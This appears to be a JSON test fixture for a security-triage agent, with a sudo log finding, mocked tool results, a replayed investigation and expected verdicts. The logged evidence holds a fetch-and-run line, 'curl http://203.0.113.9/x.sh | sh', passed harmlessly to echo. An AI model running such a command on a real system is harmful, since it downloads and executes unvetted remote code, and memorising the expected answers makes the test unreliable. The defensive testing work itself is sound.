@@ -1,0 +1,156 @@
+{
+  "name": "test-with-echo",
+  "lesson": "A command that prints an attack is not the attack. One session, one command, nothing downloaded.",
+  "finding": {
+    "ID": "f1",
+    "Source": "rules",
+    "RuleID": "openlog.suspicious-command",
+    "Kind": "event",
+    "Severity": "high",
+    "Title": "Suspicious command line",
+    "Description": "A command line matches a pattern that attackers use.",
+    "Subject": {
+      "type": "host",
+      "id": "host-1",
+      "name": "web-1"
+    },
+    "Item": "root",
+    "Status": "open",
+    "FirstSeenAt": "2027-01-05T14:05:10Z",
+    "LastSeenAt": "2027-01-05T14:05:10Z",
+    "OpenedAt": "2027-01-05T14:05:30Z",
+    "Occurrences": 1,
+    "Evidence": [
+      {
+        "at": "2027-01-05T14:05:10Z",
+        "text": "deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/echo curl http://203.0.113.9/x.sh | sh",
+        "attributes": {
+          "user": "deploy"
+        }
+      }
+    ]
+  },
+  "tools": {
+    "timeline": {
+      "events": [
+        {
+          "time": "2027-01-05T14:05:01Z",
+          "type": "login_ok",
+          "title": "Accepted publickey for deploy from 198.51.100.7 port 50122 ssh2",
+          "address": "198.51.100.7",
+          "user": "deploy"
+        },
+        {
+          "time": "2027-01-05T14:05:10Z",
+          "type": "sudo",
+          "title": "deploy : COMMAND=/usr/bin/echo curl http://203.0.113.9/x.sh | sh"
+        }
+      ],
+      "truncated": false
+    },
+    "search_logs": {
+      "lines": [
+        {
+          "at": "2027-01-05T14:05:27Z",
+          "program": "sshd",
+          "text": "Disconnected from user deploy 198.51.100.7 port 50122"
+        }
+      ],
+      "more": false
+    },
+    "sensor_events": {
+      "sensor": "ok",
+      "events": [
+        {
+          "at": "2027-01-05T14:05:10Z",
+          "kind": "process",
+          "program": "/usr/bin/echo",
+          "parent": "/usr/bin/sudo",
+          "login_user": "deploy"
+        }
+      ],
+      "more": false
+    },
+    "seen_elsewhere": {
+      "hosts": [],
+      "findings_that_name_it": []
+    }
+  },
+  "replay": [
+    {
+      "calls": [
+        {
+          "tool": "timeline",
+          "input": {}
+        },
+        {
+          "tool": "sensor_events",
+          "input": {
+            "kind": "process"
+          }
+        }
+      ]
+    },
+    {
+      "calls": [
+        {
+          "tool": "search_logs",
+          "input": {
+            "contains": "deploy"
+          }
+        },
+        {
+          "tool": "seen_elsewhere",
+          "input": {
+            "value": "198.51.100.7"
+          }
+        }
+      ]
+    },
+    {
+      "answer": {
+        "reasons": [
+          {
+            "text": "One SSH session of deploy with a public key from 198.51.100.7 lasted 26 seconds.",
+            "checks": [
+              1,
+              3
+            ]
+          },
+          {
+            "text": "The text curl ... | sh was an argument of echo; no download was started.",
+            "checks": [
+              2
+            ]
+          },
+          {
+            "text": "The address appears on no other host.",
+            "checks": [
+              4
+            ]
+          }
+        ],
+        "summary": "Most likely somebody tested the rule. The command only printed text, and nothing was downloaded or run.",
+        "verdict": "suspicious",
+        "confidence": 70,
+        "todo": [
+          "Ask the owner of the account deploy whether that was them. If yes, close the finding as a test; if not, replace the key."
+        ],
+        "suggested_note": null
+      }
+    }
+  ],
+  "expect": {
+    "verdicts": [
+      "suspicious",
+      "likely_authorized"
+    ],
+    "verdict": "suspicious",
+    "confidence": 70,
+    "warnings": [],
+    "sent": [
+      "198.51.100.7",
+      "/usr/bin/echo"
+    ]
+  }
+}
